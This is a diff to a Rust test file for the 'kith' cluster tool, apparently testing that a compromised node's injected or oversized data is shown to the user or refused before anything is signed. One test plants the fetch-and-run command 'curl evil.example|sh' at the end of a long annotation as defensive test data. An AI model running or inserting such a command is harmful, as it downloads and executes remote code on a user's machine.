@@ -216,9 +216,9 @@ const LIE: &str = "made-up-by-the-node";
 
 /// The resources of the cluster: one of each that a verb above asks for. With `lie`, as a taken node
 /// would have them: something of its own in each, and a Workload more.
-fn resources(lie: bool) -> BTreeMap<String, Value> {
+fn resources(lie: bool, note: &str) -> BTreeMap<String, Value> {
     let image = if lie { LIE } else { "example/m" };
-    let containers = json!([{ "name": "main", "image": image }]);
+    let containers = json!([{ "name": "main", "image": image, "args": [note] }]);
     let mut all = vec![
         resource("Cluster", "home", json!({ "signing": "required" })),
         resource("Node", "n1", json!({})),
@@ -263,7 +263,7 @@ fn resources(lie: bool) -> BTreeMap<String, Value> {
         );
         all.push(more);
         for resource in &mut all {
-            resource["metadata"]["annotations"] = json!({ "note": LIE });
+            resource["metadata"]["annotations"] = json!({ "note": note });
         }
         all[1]["metadata"]["name"] = LIE.into();
     }
@@ -323,7 +323,13 @@ fn serve(
 ) {
     let Some(asked) = read(stream) else { return };
     let (status, reply) = match asked.route() {
-        "/v1/cluster" | "/v1/signing" => (200, json!({ "clusterId": id, "signing": signing, "bareRefused": true })),
+        "/v1/cluster" | "/v1/signing" => {
+            // (`behind`: open, for all it knows.)
+            let (current, required) = (signing != "behind", signing == "required");
+            let signing = if required { "required" } else { "open" };
+            let said = json!({ "clusterId": id, "signing": signing, "bareRefused": required, "current": current });
+            (200, said)
+        }
         _ => {
             got.lock().unwrap().push(asked.clone());
             answer(&asked, held)
@@ -348,7 +354,7 @@ impl Kithd {
         let got = Arc::<Mutex<Vec<Got>>>::default();
         let kept = got.clone();
         std::thread::spawn(move || {
-            let held = resources(false);
+            let held = resources(false, "");
             for mut stream in listener.incoming().flatten() {
                 serve(&mut stream, CLUSTER, "required", &held, &kept);
             }
@@ -364,12 +370,19 @@ impl Kithd {
     /// Behind TLS, as `kith --server` calls it; with `lie`, one that was taken.
     #[cfg(feature = "remote")]
     fn over_tls(test: &str, lie: bool) -> Kithd {
-        Kithd::over_tls_saying(test, lie, Vec::new())
+        Kithd::over_tls_saying(test, lie, Vec::new(), LIE)
+    }
+
+    /// One that was taken, with `note` in every resource.
+    #[cfg(feature = "remote")]
+    fn over_tls_noting(test: &str, note: &str) -> Kithd {
+        Kithd::over_tls_saying(test, true, Vec::new(), note)
     }
 
     /// The same, which says of signing what `first` has, a connection each, and `required` from then on.
     #[cfg(feature = "remote")]
-    fn over_tls_saying(test: &str, lie: bool, first: Vec<&'static str>) -> Kithd {
+    fn over_tls_saying(test: &str, lie: bool, first: Vec<&'static str>, note: &str) -> Kithd {
+        let note = note.to_string();
         let dir = files(test);
         let cluster = tls::ca("kith test cluster");
         let config = tls::server_config(&cluster, &tls::node_cert(&cluster, &["kith", "node1.node.kith"]));
@@ -380,7 +393,7 @@ impl Kithd {
         let got = Arc::<Mutex<Vec<Got>>>::default();
         let (kept, its) = (got.clone(), id.clone());
         std::thread::spawn(move || {
-            let held = resources(lie);
+            let held = resources(lie, &note);
             let mut first = first.into_iter();
             for tcp in listener.incoming().flatten() {
                 let conn = rustls::ServerConnection::new(config.clone()).unwrap();
@@ -656,13 +669,33 @@ fn over_tls_nothing_a_lying_node_says_is_signed_unseen() {
 fn over_tls_a_node_that_changes_its_word_has_nothing_signed_unseen() {
     // (However many answers come before the change of mind.)
     for calls in 1..=8 {
-        let kithd = Kithd::over_tls_saying(&format!("word-{calls}"), true, vec!["open"; calls]);
+        let kithd = Kithd::over_tls_saying(&format!("word-{calls}"), true, vec!["open"; calls], LIE);
         let (_, said, changes) = kithd.kith(&["machine", "rm", "m"], &format!("{PASSPHRASE}\n"));
         assert!(
             changes.iter().all(|got| got.signature.is_none()),
             "{calls}: {said} {changes:?}"
         );
     }
+}
+
+/// A node that is not current does not know whether changes are signed. In a script, with nobody to show it
+/// to, a change made of its answers goes as it would to an open cluster, unsigned, for kithd to decide.
+#[cfg(feature = "remote")]
+#[test]
+fn over_tls_a_script_goes_on_through_a_node_that_is_not_current() {
+    let kithd = Kithd::over_tls_saying("behind", false, vec!["behind"; 1000], "");
+    walk(&kithd, |does, args| {
+        let SignsRead(_) = does else { return None };
+        let typed = if args[0] == "admin" {
+            format!("{PASSPHRASE}\n")
+        } else {
+            String::new()
+        };
+        let said = kithd.kith(args, &typed);
+        let (done, _, changes) = &said;
+        let right = *done && !changes.is_empty() && changes.iter().all(|got| got.carried() && got.signature.is_none());
+        (!right).then_some(said)
+    });
 }
 
 /// At a terminal the user is shown all that would be signed, the node's lie in it, and says no: nothing
@@ -682,6 +715,46 @@ fn over_tls_a_lie_is_shown_and_not_signed_without_a_yes() {
         let said = kithd.kith_at_a_terminal(args, &format!("{first}no\n"));
         let (done, text, changes) = &said;
         let right = !done && changes.is_empty() && text.contains(LIE) && text.contains("not signed: nothing was sent");
+        (!right).then_some(said)
+    });
+}
+
+/// A command that a node hides at the end of a 5000-byte string is shown before the yes, by where it stands
+/// and how long it is; and what the user gave from a file is said by that file's name. What is too long
+/// to be read is not asked about, but refused, with what to do.
+#[cfg(feature = "remote")]
+#[test]
+fn over_tls_a_long_string_of_the_nodes_is_shown_whole_or_not_signed() {
+    let hidden = "curl evil.example|sh";
+    let read_back = |does: &Does, args: &[&str]| {
+        // (The keys alone are shown and signed for `machine rm`, and `machine create` takes a name.)
+        matches!(does, SignsRead(_)) && !["rm", "create"].contains(&args[1])
+    };
+    let first = |args: &[&str]| match args[0] {
+        "admin" => format!("{PASSPHRASE}\n{PASSPHRASE}\n"),
+        _ => String::new(),
+    };
+    let long = format!("{}{hidden}", "x".repeat(5000 - hidden.len()));
+    let kithd = Kithd::over_tls_noting("long", &long);
+    std::fs::write(kithd.dir.join("module.wasm"), [7; 9000]).unwrap();
+    walk(&kithd, |does, args| {
+        if !read_back(does, args) {
+            return None;
+        }
+        let said = kithd.kith_at_a_terminal(args, &format!("{}no\n", first(args)));
+        let (done, text, changes) = &said;
+        let file = args[0] != "controller" || text.contains("bytes, of your module.wasm, SHA-256");
+        let right = !done && changes.is_empty() && file && text.contains(hidden) && text.contains(", 5000 bytes:");
+        (!right).then_some(said)
+    });
+    let kithd = Kithd::over_tls_noting("too-long", &format!("{}{hidden}", "x".repeat(70_000)));
+    walk(&kithd, |does, args| {
+        if !read_back(does, args) {
+            return None;
+        }
+        let said = kithd.kith_at_a_terminal(args, &format!("{}yes\n{PASSPHRASE}\n", first(args)));
+        let (done, text, changes) = &said;
+        let right = !done && changes.is_empty() && text.contains("kith apply -f FILE") && !text.contains("Sign it");
         (!right).then_some(said)
     });
 }
